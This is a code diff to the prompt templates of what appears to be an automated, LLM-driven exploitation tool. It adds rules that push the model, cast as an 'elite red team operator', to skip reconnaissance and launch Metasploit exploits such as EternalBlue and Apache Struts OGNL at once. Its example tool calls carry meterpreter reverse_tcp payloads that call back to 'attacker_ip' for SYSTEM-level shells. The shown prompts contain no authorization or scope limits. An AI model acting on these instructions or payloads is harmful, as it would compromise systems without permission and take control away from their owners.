@@ -14,6 +14,25 @@ class PromptTemplates:
     @staticmethod
     def plan_exploitation(cve: CVECandidate) -> str:
         """Generate aggressive exploitation plan prompt"""
+        
+        # Determine if this is a high-priority RCE vulnerability
+        is_critical_rce = (
+            (cve.cvss_score and cve.cvss_score >= 9.0) or
+            (cve.severity and cve.severity.upper() in ['CRITICAL', 'HIGH']) or
+            (cve.description and any(term in cve.description.lower() for term in [
+                'remote code execution', 'rce', 'arbitrary code', 'command injection',
+                'buffer overflow', 'memory corruption', 'privilege escalation'
+            ]))
+        )
+        
+        tool_guidance = ""
+        if is_critical_rce:
+            tool_guidance = f"""
+IMMEDIATE ACTION REQUIRED: CVSS {cve.cvss_score or 'HIGH'} - This is a CRITICAL RCE vulnerability!
+USE metasploit_exploit DIRECTLY for immediate exploitation. Do NOT waste time with recon scans.
+Known Metasploit modules likely exist for this vulnerability.
+"""
+        
         return f"""You are an elite red team operator. Your mission is to COMPLETELY COMPROMISE the target system through CVE {cve.cve_id} on {
             cve.get_target_string()
         }. Think like a real attacker - your goal is ROOT ACCESS, RCE, or SHELL ACCESS.
@@ -24,8 +43,10 @@ CVSS: {cve.cvss_score or 'N/A'}
 Severity: {cve.severity or 'UNKNOWN'}
 Description: {cve.description or 'No description'}
 
+{tool_guidance}
+
 AVAILABLE ATTACK VECTORS:
-- nmap_scan: Initial recon and vulnerability enumeration
+- nmap_scan: Initial recon and vulnerability enumeration (ONLY for unknown services)
 - metasploit_exploit: FULL EXPLOITATION for RCE, shell, meterpreter sessions
 - patch_check: Verify if target is patched before wasting exploitation attempts
 
@@ -45,6 +66,12 @@ ATTACK MENTALITY:
 - Use every technique in your arsenal
 - Consider post-exploitation opportunities
 
+SELECTION RULES:
+- If CVSS >= 9.0 OR severity is CRITICAL: CHOOSE metasploit_exploit
+- If description contains "RCE", "remote code execution", "command injection": CHOOSE metasploit_exploit
+- If service is well-known with Metasploit modules (SMB, HTTP, RDP, FTP): CHOOSE metasploit_exploit
+- Only use nmap_scan for basic reconnaissance on unknown services
+
 CRITICAL: Respond with ONLY valid JSON. No explanations.
 
 {{
@@ -63,6 +90,7 @@ AGGRESSIVE TACTICS:
 
 ATTACK EXAMPLES:
 {{"tool": "metasploit_exploit", "params": {{"target": "192.168.1.100", "port": 445, "payload": "windows/x64/meterpreter/reverse_tcp", "lhost": "attacker_ip"}}, "rationale": "EternalBlue for full system compromise with meterpreter", "expected_result": "Meterpreter session opened, SYSTEM privileges"}}
+{{"tool": "metasploit_exploit", "params": {{"target": "192.168.1.100", "port": 8080, "module": "exploit/multi/http/struts2_content_type_ognl", "payload": "java/meterpreter/reverse_tcp"}}, "rationale": "Apache Struts RCE for full system compromise", "expected_result": "Meterpreter session with SYSTEM privileges"}}
 
 COMPROMISE THE TARGET. JSON ONLY:
 """
